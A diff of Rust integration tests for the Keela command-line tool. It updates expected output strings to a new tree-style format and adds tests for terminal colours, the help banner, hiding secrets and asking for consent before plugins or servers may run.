@@ -133,12 +133,74 @@ fn an_unknown_command_is_a_usage_error_on_standard_error() {
     assert!(String::from_utf8(output.stderr).unwrap().contains("'pinch'"));
 }
 
+/// Colors help whoever wants them, and nobody has to clean them out of a file.
+#[cfg(target_os = "linux")]
+#[test]
+fn only_a_terminal_that_wants_colors_gets_them() {
+    let folder = Folder::new("colors", &[("main.keela", "const a = b\n")]);
+
+    let check = |variable: Option<(&str, &str)>| {
+        let mut command = folder.command(&["check"]);
+
+        // The log of a build shows colors whatever its terminal is, so this is not about one.
+        command.env_remove("CI").env("TERM", "xterm-256color").envs(variable);
+
+        colored_in_terminal(command, "")
+    };
+
+    let colored = check(None);
+
+    // The place is dim, the message bold, and the code and the mark are red.
+
+    assert!(colored.contains("\u{1b}[2mmain.keela:1:11:\u{1b}[0m \u{1b}[1m"), "{colored:?}");
+    assert!(colored.contains("\u{1b}[31m[K201]\u{1b}[0m"), "{colored:?}");
+    assert!(colored.contains("\u{1b}[31m^\u{1b}[0m"), "{colored:?}");
+
+    for variable in [("NO_COLOR", "1"), ("TERM", "dumb")] {
+        assert!(!check(Some(variable)).contains('\u{1b}'), "{variable:?}");
+    }
+
+    assert!(!folder.run(&["check"]).1.contains('\u{1b}'));
+}
+
+/// A banner in pieces says nothing, and nobody wants one in a file.
+#[cfg(target_os = "linux")]
+#[test]
+fn the_banner_needs_a_terminal_with_room() {
+    let folder = Folder::new("banner", &[]);
+
+    let with = |columns: u32| {
+        let mut command = Command::new("sh");
+        let script = format!("stty rows 24 cols {columns} && exec \"$1\" --help");
+
+        command.current_dir(&folder.0).args(["-c", &script, "sh", env!("CARGO_BIN_EXE_keela")]);
+        command_in_terminal(command, "")
+    };
+
+    assert!(with(80).contains("██╗  ██╗███████╗"));
+
+    let narrow = with(30);
+
+    assert!(!narrow.contains("██╗") && narrow.contains("▌ Set Up Agents"), "{narrow}");
+
+    // The terminal wraps it, so nothing is left out.
+
+    assert!(
+        narrow.contains("build    Make one executable from a program, or the files of a setup")
+    );
+
+    assert!(!folder.run(&["--help"]).1.contains("██╗"));
+}
+
 #[test]
 fn no_command_shows_the_help() {
     let output = keela(&[]);
 
     assert_eq!(output.status.code(), Some(2));
-    assert!(String::from_utf8(output.stderr).unwrap().contains("Usage: keela [OPTIONS] <COMMAND>"));
+
+    assert!(
+        String::from_utf8(output.stderr).unwrap().contains("▌ Usage\nkeela <command> [options]\n")
+    );
 }
 
 #[test]
@@ -255,6 +317,9 @@ fn run_keeps_the_end_of_a_program_apart_from_its_output() {
 "
     );
 
+    // What stops a program is often no mistake in its source.
+    let expected = expected.replace("1 mistake. ", "");
+
     assert_eq!(folder.run(&["run"]), (1, "before\n".to_owned(), expected));
 }
 
@@ -324,7 +389,7 @@ fn a_long_line_is_cut_around_its_mistake() {
 fn a_file_that_is_not_there_has_its_own_exit_code() {
     let folder = Folder::new("missing", &[]);
 
-    let expected = (3, String::new(), "there is no file main.keela. [K001]\n".to_owned());
+    let expected = (3, String::new(), "There is no file main.keela. [K001]\n".to_owned());
 
     assert_eq!(folder.run(&["check"]), expected);
     assert_eq!(folder.run(&["fmt", "main.keela"]).0, 3);
@@ -376,14 +441,18 @@ fn fmt_changes_only_what_it_should() {
         ],
     );
 
-    let listed = "main.keela\nteam/other.keela\n2 files are not formatted. Run the same command without `--check`.\n";
+    let listed = "▌ Not Formatted\n├─ main.keela\n└─ team/other.keela\n\n2 files are not formatted. Run the same command without `--check`.\n";
 
     assert_eq!(folder.run(&["fmt", "--check"]), (1, listed.into(), String::new()));
     assert_eq!(folder.read("main.keela"), "const  a=1");
 
     assert_eq!(
         folder.run(&["fmt"]),
-        (0, "main.keela\nteam/other.keela\nFormatted 2 files.\n".into(), String::new())
+        (
+            0,
+            "▌ Formatted\n├─ main.keela\n└─ team/other.keela\n\nFormatted 2 files.\n".into(),
+            String::new()
+        )
     );
 
     assert_eq!(folder.read("main.keela"), "const a = 1\n");
@@ -424,7 +493,11 @@ fn a_file_is_formatted_once_whatever_it_is_called() {
     let (code, text, _) = folder.run(&["fmt", "--check", ".", "./main.keela", "main.keela"]);
 
     assert_eq!(code, 1);
-    assert!(text.starts_with("main.keela\n1 file is not formatted."), "{text}");
+
+    assert!(
+        text.starts_with("▌ Not Formatted\n└─ main.keela\n\n1 file is not formatted."),
+        "{text}"
+    );
 }
 
 #[test]
@@ -992,8 +1065,14 @@ fn in_terminal(folder: &Folder, arguments: &[&str], typed: &str) -> String {
     command_in_terminal(folder.command(arguments), typed)
 }
 
+/// What somebody reads there. The colors have tests of their own.
 #[cfg(target_os = "linux")]
-fn command_in_terminal(mut command: Command, typed: &str) -> String {
+fn command_in_terminal(command: Command, typed: &str) -> String {
+    anstream::adapter::strip_str(&colored_in_terminal(command, typed)).to_string()
+}
+
+#[cfg(target_os = "linux")]
+fn colored_in_terminal(mut command: Command, typed: &str) -> String {
     use std::io::Write;
 
     use rustix::pty::{OpenptFlags, grantpt, openpt, ptsname, unlockpt};
@@ -1036,15 +1115,15 @@ fn an_answer_counts_until_something_changes() {
 
     let refused = run("\n");
 
-    assert!(refused.contains("  read `notes`\n  write and remove `notes`\n"), "{refused}");
-    assert!(refused.contains("Allow this? [y/N] "), "{refused}");
+    assert!(refused.contains("├─ Read `notes`\n├─ Write and remove `notes`\n"), "{refused}");
+    assert!(refused.contains("\n\nAllow this? [y/N]\n› "), "{refused}");
     assert!(refused.contains("did not run, because you did not agree"), "{refused}");
     assert!(!refused.contains("it ran"), "{refused}");
 
     // The end of the input is a no as well.
     let ended = run("\x04");
 
-    assert!(ended.contains("[y/N] \n"), "{ended:?}");
+    assert!(ended.contains("[y/N]\n› \n"), "{ended:?}");
 
     let agreed = run("y\n");
 
@@ -1229,9 +1308,11 @@ fn build_puts_a_program_and_its_runtime_into_one_file() {
 
     assert_eq!(
         rest,
-        "It does not ask whoever runs it, and may
-  read `notes`
-  run `git`
+        "
+▌ What It May Do Without Asking
+├─ Read `notes`
+└─ Run `git`
+
 A command can do everything that you can, also what is not in this list.\n"
     );
 
@@ -1290,7 +1371,7 @@ fn build_does_not_replace_what_keela_did_not_build() {
     let (code, _, beside) = build(&folder, &keela, &["--output", "nowhere/main"]);
 
     assert_eq!(code, 3);
-    assert!(beside.starts_with("cannot write nowhere/main: "), "{beside}");
+    assert!(beside.starts_with("Cannot write nowhere/main: "), "{beside}");
 }
 
 #[test]
@@ -1369,16 +1450,20 @@ fn explain_says_what_a_field_takes() {
     let (code, result, _) = folder.run(&["explain"]);
 
     assert_eq!(code, 0);
-    assert!(result.contains("  agent     Does one kind of work"), "{result}");
+    assert!(result.contains("├─ agent\n│  └─ Does one kind of work"), "{result}");
 
     let (_, result, _) = folder.run(&["explain", "skill"]);
 
-    assert!(result.starts_with("skill: Something to look up when a task needs it\n\n"), "{result}");
+    assert!(
+        result.starts_with("▌ skill\nSomething to look up when a task needs it\n\n"),
+        "{result}"
+    );
+
     assert!(result.contains("Takes `String`, required\n"), "{result}");
 
     let (_, result, _) = folder.run(&["explain", "agent.tools"]);
 
-    assert!(result.contains("  web_search  Searches the web\n"), "{result}");
+    assert!(result.contains("└─ web_search\n   └─ Searches the web\n"), "{result}");
 
     let (_, result, _) = folder.run(&["explain", "agent.allow", "--json"]);
 
@@ -1472,11 +1557,11 @@ fn target_test_says_what_a_plugin_is_missing() {
     let (code, result, _) = folder.run(&["target", "test", "./plugin.sh"]);
 
     assert_eq!(code, 1);
-    assert!(result.contains("no   It refuses a version of the protocol"), "{result}");
+    assert!(result.contains("✗ It refuses a version of the protocol"), "{result}");
 
     assert!(
         result.contains(
-            "it speaks version 7, and this Keela speaks version 3 of the protocol. Update Keela"
+            "─ It speaks version 7, and this Keela speaks version 3 of the protocol. Update Keela\n"
         ),
         "{result}"
     );
@@ -1497,7 +1582,7 @@ fn target_test_says_what_a_plugin_is_missing() {
         folder.run(&["target", "test", "--fixtures", "setups", "./plugin.sh"]);
 
     assert_eq!((code, result.as_str()), (3, ""));
-    assert!(errors.starts_with("cannot open the fixtures in setups: "), "{errors}");
+    assert!(errors.starts_with("Cannot open the fixtures in setups: "), "{errors}");
     assert_eq!(folder.run(&["target", "test", "--record", "./plugin.sh"]).0, 2);
 }
 
@@ -1515,8 +1600,8 @@ fn target_test_tries_whole_setups() {
     let (_, result, errors) = folder.run(&test);
 
     assert_eq!(errors, "");
-    assert!(result.contains("yes  It exports every fixture\n"), "{result}");
-    assert!(result.contains("yes  It writes every fixture so that an export says"), "{result}");
+    assert!(result.contains("✓ It exports every fixture\n"), "{result}");
+    assert!(result.contains("✓ It writes every fixture so that an export says"), "{result}");
     assert!(folder.read("setups/team/export.json").contains("Be kind."));
     assert!(folder.read("setups/team/write.json").contains(".paper/writer.md"));
 }
@@ -1644,7 +1729,12 @@ pub agent guest {
     let (code, result, _) = folder.run(&["target", "add", "desk.sh", "--allow"]);
 
     assert_eq!(code, 0);
-    assert!(result.starts_with("desk  Desk 1.2\n  sha256 "), "{result}");
+
+    assert!(
+        result.starts_with("▌ Target Plugins\n└─ desk\n   ├─ Desk 1.2\n   ├─ From "),
+        "{result}"
+    );
+
     assert!(result.ends_with("A setup names it as in `targets = [desk]`.\n"), "{result}");
 
     // The file that it came from is not needed any more.
@@ -1659,7 +1749,7 @@ pub agent guest {
     assert_eq!(code, 1);
     assert!(result.contains("Desk has nothing like `model`"), "{result}");
 
-    assert!(result.contains("`desk` leaves out `description` of the agent `guest`."), "{result}");
+    assert!(result.contains("└─ desk\n   └─ `description` of the agent `guest`\n"), "{result}");
 
     let (_, result, _) = folder.run(&["check", "--target", "desk", "--json"]);
 
@@ -1671,7 +1761,7 @@ pub agent guest {
     let (code, _, said) = folder.run(&["check", "--target", "phone"]);
 
     assert_eq!(code, 3);
-    assert!(said.contains("no plugin for the target `phone` is installed"), "{said}");
+    assert!(said.contains("No plugin for the target `phone` is installed"), "{said}");
 
     let (_, result, _) = folder.run(&["target", "list", "--json"]);
 
@@ -1756,7 +1846,7 @@ fn a_plugin_that_comes_with_keela_is_installed_by_name() {
     assert_eq!(code, 3);
 
     assert!(
-        said.contains("no plugin for `tablet` comes with Keela. It has `cell_phone`, `desk`"),
+        said.contains("No plugin for `tablet` comes with Keela. It has `cell_phone`, `desk`"),
         "{said}"
     );
 
@@ -1781,7 +1871,7 @@ fn a_plugin_that_comes_with_keela_is_installed_by_name() {
     let (code, result, said) = run(&["target", "add", "desk", "--allow"]);
 
     assert_eq!(code, 0, "{said}");
-    assert!(result.starts_with("desk  Desk 1.2\n"), "{result}");
+    assert!(result.contains("─ desk\n   ├─ Desk 1.2\n"), "{result}");
     assert_eq!(run(&["target", "add", "keela-plugin-cell-phone", "--allow"]).0, 0);
     assert_eq!(run(&["check"]).0, 0);
 
@@ -1905,12 +1995,12 @@ fn a_plugin_is_installed_and_replaced_only_after_a_yes() {
 
     assert!(no.contains("It is Desk 1.3, and it replaces Desk 1.2 for `desk`."), "{no}");
     assert!(no.contains("It can also show you commands of desk."), "{no}");
-    assert!(folder.run(&["target", "list"]).1.starts_with("desk  Desk 1.2\n"));
+    assert!(folder.run(&["target", "list"]).1.contains("─ desk\n   ├─ Desk 1.2\n"));
 
     let (_, replaced, _) = folder.run(&["target", "add", "new.sh", "--allow", "--json"]);
 
     assert!(replaced.contains(r#""replaced":{"name":"desk","title":"Desk","version":"1.2""#));
-    assert!(folder.run(&["target", "list"]).1.starts_with("desk  Desk 1.3\n"));
+    assert!(folder.run(&["target", "list"]).1.contains("─ desk\n   ├─ Desk 1.3\n"));
 }
 
 /// Keela runs these commands itself, so nobody may miss one, also not in the next version of a plugin.
@@ -1940,11 +2030,11 @@ fn everybody_sees_what_keela_can_run_for_a_plugin() {
     let (_, added, said) = folder.run(&["target", "add", "old.sh", "--allow"]);
 
     let shown = "
-  lets Keela run `desk status` and `desk doctor` to see what is there
-  lets Keela run `desk check FILE` to check the file
-  lets Keela run `desk show NEW` to read its settings
-  lets Keela run `desk take FILE` to give it the file
-  gives its program the variable `DESK_HOME` from your environment
+   ├─ Lets Keela run `desk status` and `desk doctor` to see what is there
+   ├─ Lets Keela run `desk check FILE` to check the file
+   ├─ Lets Keela run `desk show NEW` to read its settings
+   ├─ Lets Keela run `desk take FILE` to give it the file
+   ├─ Gives its program the variable `DESK_HOME` from your environment
 ";
 
     assert!(added.contains(shown), "{added}{said}");
@@ -1962,7 +2052,7 @@ fn everybody_sees_what_keela_can_run_for_a_plugin() {
     let no = in_terminal(&folder, &["target", "add", "new.sh"], "y\nn\n");
 
     assert!(
-        no.contains("It lets Keela run `desk restart` to start it again.\nReplace it?"),
+        no.contains("It lets Keela run `desk restart` to start it again.\n\nReplace it?"),
         "{no}"
     );
 }
@@ -1992,8 +2082,8 @@ fn somebody_sees_where_a_plugin_downloads_from() {
     let (_, added, said) = folder.run(&["target", "add", "old.sh", "--allow"]);
 
     let shown = "
-  lets Keela download `desk` from `https://desk.example/ada/`, for a setup that names a version
-  lets Keela run `desk --version` to ask for its version
+   ├─ Lets Keela download `desk` from `desk.example/ada`, for a setup that names a version
+   ├─ Lets Keela run `desk --version` to ask for its version
 ";
 
     assert!(added.contains(shown), "{added}{said}");
@@ -2012,7 +2102,7 @@ fn somebody_sees_where_a_plugin_downloads_from() {
 
     assert!(
         no.contains(
-            "It lets Keela download `desk` from `https://desk.example/eve/`, also when that leads to `files.example`, for a setup that names a version.\nReplace it?"
+            "It lets Keela download `desk` from `desk.example/eve`, also when that leads to `files.example`, for a setup that names a version.\n\nReplace it?"
         ),
         "{no}"
     );
@@ -2076,8 +2166,8 @@ fn a_setup_is_built_into_files() {
     let (code, result, errors) = folder.run(&["build"]);
 
     assert_eq!((code, errors.as_str()), (0, ""), "{result}");
-    assert!(result.contains("`paper` leaves out `hooks` of the agent `reviewer`."), "{result}");
-    assert!(result.contains("  paper/.paper/settings.json  (shared)\n"), "{result}");
+    assert!(result.contains("└─ paper\n   └─ `hooks` of the agent `reviewer`\n"), "{result}");
+    assert!(result.contains("─ paper/.paper/settings.json, shared\n"), "{result}");
     assert!(result.contains("needs the value of `TICKETS_TOKEN`"), "{result}");
     assert!(result.contains("these go nowhere: agent `writer`."), "{result}");
     assert_eq!(folder.read("build/paper/.paper/reviewer.md"), "\n\nLook for bugs first.\n");
@@ -2134,12 +2224,12 @@ fn a_plan_shows_every_change_and_makes_none() {
     assert_eq!((code, errors.as_str()), (0, ""), "{result}");
 
     for line in [
-        "`paper` leaves out `hooks` of the agent `reviewer`.",
-        "  + add     .paper/reviewer.md  for paper\n",
-        "  + add     .paper/settings.json, `servers.tickets`  for paper, gets `TICKETS_TOKEN`\n",
-        "What it can do then\n  + add     server tickets: runs `tickets`, where `TOKEN` is `${TICKETS_TOKEN}`  for paper\n",
+        "└─ paper\n   └─ `hooks` of the agent `reviewer`\n",
+        "▌ Paper\n├─ + add .paper/reviewer.md\n",
+        "└─ + add .paper/settings.json, `servers.tickets`, gets `TICKETS_TOKEN`\n",
+        "▌ What Can Run Then\n└─ + add server `tickets` for Paper\n   └─ Runs `tickets`, where `TOKEN` is `${TICKETS_TOKEN}`\n",
         "Missing the value of `TICKETS_TOKEN`.",
-        "2 to add, 0 to change, 0 to remove. Nothing is changed yet.",
+        "\n\n2 to add, 0 to change, 0 to remove in ",
     ] {
         assert!(result.contains(line), "{line}\n{result}");
     }
@@ -2194,7 +2284,12 @@ fn a_plan_stops_at_files_of_somebody_else() {
     let (code, result, errors) = folder.run(&["plan", "--output", "team.plan"]);
 
     assert_eq!(code, 3);
-    assert!(result.contains("In the way .paper/reviewer.md: it is there already"), "{result}");
+
+    assert!(
+        result.contains("▌ In The Way\n└─ .paper/reviewer.md\n   └─ It is there already"),
+        "{result}"
+    );
+
     assert!(errors.contains("1 thing in the way"), "{errors}");
     assert!(!folder.0.join("team.plan").exists());
 
@@ -2211,7 +2306,7 @@ fn a_plan_stops_at_files_of_somebody_else() {
     let (code, result, _) = folder.run(&["plan", "nowhere.keela", "--target", "paper", "--home"]);
 
     assert_eq!(code, 0, "{result}");
-    assert!(result.contains("+ add     .paper/a.md"), "{result}");
+    assert!(result.contains("+ add .paper/a.md"), "{result}");
 }
 
 #[test]
@@ -2246,12 +2341,17 @@ fn a_setup_is_applied_and_removed_without_a_trace() {
     let (code, _, errors) = folder.run(&["apply", "--yes", "--allow"]);
 
     assert_eq!(code, 3);
-    assert!(errors.contains("a secret has no value here"), "{errors}");
+    assert!(errors.contains("A secret has no value here"), "{errors}");
 
     let (code, result, errors) = run(&["apply", "--yes", "--allow"]);
 
     assert_eq!((code, errors.as_str()), (0, ""), "{result}");
-    assert!(result.contains("Done: 2 added, 0 changed, 0 removed."), "{result}");
+
+    // Nobody answered a question right before, so it says where that was.
+    let done =
+        format!("✓ Gave the setup `main` to Paper, with 2 added in {}.\n", folder.0.display());
+
+    assert!(result.contains(&done), "{result}");
     assert!(!result.contains("s3cret"));
     assert!(folder.read(".paper/settings.json").contains("\"TOKEN\": \"s3cret\""));
 
@@ -2263,7 +2363,7 @@ fn a_setup_is_applied_and_removed_without_a_trace() {
     let (code, _, errors) = run(&["remove", "other.keela", "--yes"]);
 
     assert_eq!(code, 3);
-    assert!(errors.contains("nothing of other.keela is here. Keela has parts of"), "{errors}");
+    assert!(errors.contains("Nothing of other.keela is here. Keela has parts of"), "{errors}");
 
     let (code, result, _) = run(&["remove", "--yes", "--json"]);
     let json: serde_json::Value = serde_json::from_str(&result).unwrap();
@@ -2297,14 +2397,18 @@ fn with_secret(folder: &Folder, arguments: &[&str]) -> (i32, String, String) {
     (output.status.code().unwrap(), text(output.stdout), text(output.stderr))
 }
 
-const EDITED: &str = "  ! drift   .paper/reviewer.md  for paper, and stays
-      - Look for \\u{1b}[2Jtypos first.
-      + Look for bugs first.
-      To write what the setup has, add `--overwrite .paper/reviewer.md`.
-  ! drift   .paper/settings.json, `servers.tickets`  for paper, and stays
-      - tickets.environment.TOKEN = [not shown]
-      + tickets.environment.TOKEN = \"${TICKETS_TOKEN}\"
-      To write what the setup has, add `--overwrite .paper/settings.json:servers.tickets`.
+const EDITED: &str = "▌ Paper
+├─ ! drift .paper/reviewer.md
+│  ├─ - Look for \\u{1b}[2Jtypos first.
+│  └─ + Look for bugs first.
+
+└─ ! drift .paper/settings.json, `servers.tickets`
+   ├─ - tickets.environment.TOKEN = [not shown]
+   └─ + tickets.environment.TOKEN = \"${TICKETS_TOKEN}\"
+
+2 files are not what the setup says: 2 things were changed outside Keela, and stay as they are.
+Move the edit into the setup, or overwrite it with `--overwrite .paper/reviewer.md`.
+Move the edit into the setup, or overwrite it with `--overwrite .paper/settings.json:servers.tickets`.
 ";
 
 #[test]
@@ -2316,10 +2420,13 @@ fn an_edit_is_shown_and_stays_until_somebody_names_it() {
     let (code, result, errors) = run(&["plan"]);
 
     assert_eq!((code, errors.as_str()), (0, ""), "{result}");
-    assert!(result.contains(EDITED), "{result}");
 
-    assert!(result.contains("2 files are not what the setup says: 2 things were changed outside Keela, and stay as they are. Overwrite \
-             each with `--overwrite`, or move the edits into the setup.\n"), "{result}");
+    let numbers = format!("0 to add, 0 to change, 0 to remove in {}.\n", folder.0.display());
+
+    assert!(
+        result.contains(&EDITED.replace("2 files are", &format!("{numbers}2 files are"))),
+        "{result}"
+    );
 
     let (_, result, _) = run(&["plan", "--overwrite", ".paper/reviewer.md", "--json"]);
     let json: serde_json::Value = serde_json::from_str(&result).unwrap();
@@ -2366,9 +2473,10 @@ fn an_edit_is_shown_and_stays_until_somebody_names_it() {
     assert_eq!((code, errors.as_str()), (0, ""), "{result}");
 
     assert!(
-        result.contains(
-            "Done: 1 added, 0 changed, 0 removed. 2 files are not what the setup says: 2 things"
-        ),
+        result.contains(&format!(
+            "with 1 added in {}.\n2 files are not what the setup says: 2 things",
+            folder.0.display()
+        )),
         "{result}"
     );
 
@@ -2378,13 +2486,18 @@ fn an_edit_is_shown_and_stays_until_somebody_names_it() {
     let (code, _, errors) = run(&["apply", "--yes", "--overwrite", ".paper"]);
 
     assert_eq!(code, 3);
-    assert!(errors.contains("nobody changed `.paper` since Keela wrote it"), "{errors}");
+    assert!(errors.contains("Nobody changed `.paper` since Keela wrote it"), "{errors}");
 
     let name = ".paper/settings.json:servers.tickets";
     let (code, result, _) = run(&["apply", "--yes", "--overwrite", name]);
 
     assert_eq!(code, 0, "{result}");
-    assert!(result.contains("1 changed, 0 removed. .paper/"), "{result}");
+
+    assert!(
+        result.contains(&format!("with 1 changed in {}.\n.paper/", folder.0.display())),
+        "{result}"
+    );
+
     assert!(folder.read(".paper/settings.json").contains("s3cret"));
     assert!(folder.read(".paper/reviewer.md").contains("typos"));
 
@@ -2392,10 +2505,12 @@ fn an_edit_is_shown_and_stays_until_somebody_names_it() {
     let (code, result, _) = run(&["remove", "--yes"]);
 
     assert_eq!(code, 0, "{result}");
-    assert!(result.contains("      It is yours now.\n"), "{result}");
 
     assert!(
-        result.contains("removed. 1 thing was changed outside Keela, and stays as yours.\n"),
+        result.contains(&format!(
+            " removed in {}.\n1 thing was changed outside Keela, and stays as yours.\n",
+            folder.0.display()
+        )),
         "{result}"
     );
 
@@ -2427,7 +2542,7 @@ fn an_edit_of_what_the_setup_has_no_more_is_named_each_time() {
 
         assert!(
             result.contains(
-                "The setup has it no more. Put it back in there with the edit, or, to remove it, add \
+                "The setup has it no more. Put it back in there with the edit, or remove it with \
                  `--overwrite .paper/reviewer.md`."
             ),
             "{result}"
@@ -2478,10 +2593,7 @@ fn an_edit_answers_no_question_about_what_can_run() {
 
     assert_eq!(code, 0, "{result}");
 
-    assert!(
-        result.contains("for paper, but an edit that stays can still do what it did\n"),
-        "{result}"
-    );
+    assert!(result.contains("─ But an edit that stays can still do what it did\n"), "{result}");
 
     assert!(!folder.0.join(".paper/settings.json").exists());
 
@@ -2492,7 +2604,7 @@ fn an_edit_answers_no_question_about_what_can_run() {
     let (code, _, errors) = run(&["apply", "--yes"]);
 
     assert_eq!(code, 3);
-    assert!(errors.contains("the setup has something that can run"), "{errors}");
+    assert!(errors.contains("The setup has something that can run"), "{errors}");
     assert!(!folder.0.join(".paper/settings.json").exists());
 
     assert_eq!(run(&["apply", "--yes", "--allow"]).0, 0);
@@ -2511,7 +2623,7 @@ fn an_edit_answers_no_question_about_what_can_run() {
     // The part that was held up could bring it, too, so it is asked about once more.
     let (_, result, _) = run(&["plan", "--overwrite", ".paper/reviewer.md"]);
 
-    assert!(result.contains("for paper, and can be there already\n"), "{result}");
+    assert!(result.contains("─ And can be there already\n"), "{result}");
 
     let (_, result, _) = run(&["plan", "--overwrite", ".paper/reviewer.md", "--json"]);
     let json: serde_json::Value = serde_json::from_str(&result).unwrap();
@@ -2596,12 +2708,12 @@ fn somebody_is_asked_about_each_edit() {
 
     let shown = in_terminal(&folder, &["apply", "--allow"], "y\nn\ny\n");
 
-    assert!(shown.contains("1 changed, 0 removed. .paper/"), "{shown}");
+    assert!(shown.contains("with 1 changed.\n.paper/"), "{shown}");
     assert!(folder.read(".paper/reviewer.md").contains("bugs"));
 
     // What gets lost has to be there before the answer, and once is enough.
     let (before, after) = shown.split_once("Make these changes?").unwrap();
-    let left_out = "`paper` leaves out `hooks` of the agent `reviewer`.";
+    let left_out = "└─ paper\n   └─ `hooks` of the agent `reviewer`\n";
 
     assert!(before.contains(left_out) && !after.contains(left_out), "{shown}");
 
@@ -2640,7 +2752,7 @@ fn a_saved_plan_is_done_exactly_or_not_at_all() {
 
     fs::write(folder.0.join("main.keela"), TEAM.replace("bugs", "typos")).unwrap();
 
-    assert!(run(&apply, "a").1.contains("the setup is different since the plan was made"));
+    assert!(run(&apply, "a").1.contains("The setup is different since the plan was made"));
 
     fs::write(folder.0.join("main.keela"), TEAM).unwrap();
     fs::create_dir(folder.0.join(".paper")).unwrap();
@@ -2692,13 +2804,17 @@ fn somebody_agrees_to_the_changes_and_to_what_can_run() {
 
     let shown = in_terminal(&folder, &["apply"], "y\nn\n");
 
-    assert!(shown.contains("This can run or be reached from now on"), "{shown}");
+    assert!(
+        shown.contains("Let server `tickets` run or connect with your rights? [y/N]"),
+        "{shown}"
+    );
+
     assert!(shown.contains("because you did not allow it"), "{shown}");
     assert!(!folder.0.join(".paper").exists());
 
     let shown = in_terminal(&folder, &["apply"], "y\ny\n");
 
-    assert!(shown.contains("Done: 2 added"), "{shown}");
+    assert!(shown.contains("with 2 added."), "{shown}");
     assert_eq!(shown.matches(".paper/reviewer.md").count(), 1, "shown once: {shown}");
 
     // A long command shows in full where somebody agrees to it.
@@ -2708,15 +2824,18 @@ fn somebody_agrees_to_the_changes_and_to_what_can_run() {
     fs::write(folder.0.join("main.keela"), text).unwrap();
 
     let shown = in_terminal(&folder, &["apply"], "y\nn\n");
-    let (first, second) = shown.split_once("This can run").unwrap();
+    let (first, second) = shown.split_once("Make these changes?").unwrap();
 
     assert!(first.contains("more letters") && !first.contains("evil"), "{shown}");
     assert!(second.contains("evil") && !second.contains("more letters"), "{shown}");
 
     // What goes away needs no second question.
 
+    let shown = in_terminal(&folder, &["remove"], "y\n");
+
     assert!(
-        in_terminal(&folder, &["remove"], "y\n").contains("Done: 0 added, 0 changed, 2 removed.")
+        shown.ends_with("\n✓ Took the setup `main` away from Paper, with 2 removed.\n"),
+        "{shown}"
     );
 }
 
@@ -2835,7 +2954,7 @@ fn a_build_says_what_a_setup_is_missing() {
     assert_eq!(code, 3);
 
     assert!(
-        errors.starts_with("nothing in nowhere.keela says which target it is for."),
+        errors.starts_with("Nothing in nowhere.keela says which target it is for."),
         "{errors}"
     );
 
@@ -2884,7 +3003,12 @@ fn an_export_shares_no_secret() {
 
     assert_eq!((code, errors.as_str()), (0, ""), "{result}");
     assert!(result.contains("Whoever uses it needs one for `TICKETS_TOKEN`."), "{result}");
-    assert!(result.contains("Left out .till/colors: Keela has no colors\n"), "{result}");
+
+    assert!(
+        result.contains("▌ Left Out\n└─ .till/colors\n   └─ Keela has no colors\n"),
+        "{result}"
+    );
+
     assert!(source.contains("\"TICKETS_TOKEN\" = secret(\"TICKETS_TOKEN\")"), "{source}");
     assert!(source.contains("// - .till/colors: Keela has no colors\n"), "{source}");
     assert!(!source.contains("a-real-key"), "{source}");
@@ -2904,7 +3028,7 @@ fn an_export_shares_no_secret() {
     let (code, result, errors) = folder.run(&["export", "till", "--output", "leaky.keela"]);
 
     assert_eq!(code, 3);
-    assert!(result.contains("Look at `instructions` of the agent `cashier`"), "{result}");
+    assert!(result.contains("─ `instructions` of the agent `cashier`: "), "{result}");
     assert!(errors.contains("add `--reviewed`"), "{errors}");
     assert!(!format!("{result}{errors}").contains("a-real-key"));
     assert!(!folder.0.join("leaky.keela").exists());
@@ -2943,7 +3067,7 @@ fn an_export_without_anything_to_read_says_why() {
     let (code, _, errors) = folder.run(&["export", "till"]);
 
     assert_eq!(code, 3);
-    assert!(errors.starts_with("no plugin for the target `till` is installed."), "{errors}");
+    assert!(errors.starts_with("No plugin for the target `till` is installed."), "{errors}");
 
     let (code, _, errors) = folder.run(&["export", "till", "--output", "till.txt"]);
 
@@ -2991,7 +3115,7 @@ fn an_error_of_an_export_quotes_nothing() {
         let (code, result, errors) = folder.run(&["export", "till"]);
 
         assert_eq!(code, 3, "{name}: {result}{errors}");
-        assert!(errors.contains("the plugin for Till"), "{name}: {errors}");
+        assert!(errors.contains("The plugin for Till"), "{name}: {errors}");
         assert!(!format!("{result}{errors}").contains("a-real-key"), "{name}: {result}{errors}");
         assert!(!folder.0.join("till.keela").exists(), "{name}");
     }
@@ -3004,7 +3128,7 @@ fn an_export_wants_a_name_that_keela_can_read() {
     for (name, why) in [
         ("a-b.keela", "Begin it with a small letter"),
         ("2x.keela", "Begin it with a small letter"),
-        ("missing/x.keela", "the folder missing is not there"),
+        ("missing/x.keela", "The folder missing is not there"),
     ] {
         let (code, _, errors) = folder.run(&["export", "till", "--output", name]);
 
@@ -3046,7 +3170,7 @@ fn an_export_of_far_too_much_is_refused() {
     let (code, _, errors) = folder.run(&["export", "till"]);
 
     assert_eq!(code, 3);
-    assert!(errors.starts_with("the setup of Till has more than 2000 parts"), "{errors}");
+    assert!(errors.starts_with("The setup of Till has more than 2000 parts"), "{errors}");
 }
 
 #[test]
@@ -3061,7 +3185,11 @@ fn a_file_that_the_example_cannot_name_is_left_out() {
     let (code, result, errors) = folder.run(&["export", "paper"]);
 
     assert_eq!(code, 0, "{errors}");
-    assert!(result.contains("Left out .paper/later/b.md: no agent can have this name"), "{result}");
+
+    assert!(
+        result.contains("─ .paper/later/b.md\n   └─ No agent can have this name\n"),
+        "{result}"
+    );
 }
 
 /// Files that nobody misses stand behind what can be a risk.
@@ -3102,8 +3230,8 @@ fn an_export_names_its_places_and_what_the_plugin_says_first() {
 
     let at = |line: &str| result.find(line).unwrap_or_else(|| panic!("{line}: {result}"));
 
-    assert!(at("Left out .till/config:") < at("Left out .till/colors:"));
-    assert!(at("Left out own 48:") < at("Left out .till/a/00.png:"));
+    assert!(at("─ .till/config\n") < at("─ .till/colors\n"));
+    assert!(at("─ own 48\n") < at("─ .till/a/00.png\n"));
 
     // An error has room for a few reasons only.
 
@@ -3130,7 +3258,9 @@ fn an_export_names_its_places_and_what_the_plugin_says_first() {
 /// The code, the last line for people, and what the plan as JSON says.
 fn looked_at(folder: &Folder, arguments: &[&str]) -> (i32, String, serde_json::Value) {
     let (code, result, _) = with_secret(folder, arguments);
-    let last = result.lines().last().unwrap_or_default().to_owned();
+
+    // The last group is what it comes to.
+    let last = result.trim_end().rsplit("\n\n").next().unwrap_or_default().to_owned();
     let (same, json, _) = with_secret(folder, &[arguments, &["--json"]].concat());
     let json: serde_json::Value = serde_json::from_str(&json).unwrap();
 
